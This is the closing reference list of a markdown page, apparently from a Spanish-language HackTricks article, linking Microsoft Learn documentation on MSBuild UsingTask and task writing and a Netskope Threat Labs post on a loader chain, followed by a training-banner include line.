+- [29] [Microsoft Learn: elemento UsingTask (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn: escribir tareas para MSBuild](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs: dentro de la nueva cadena de PavinLoader](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
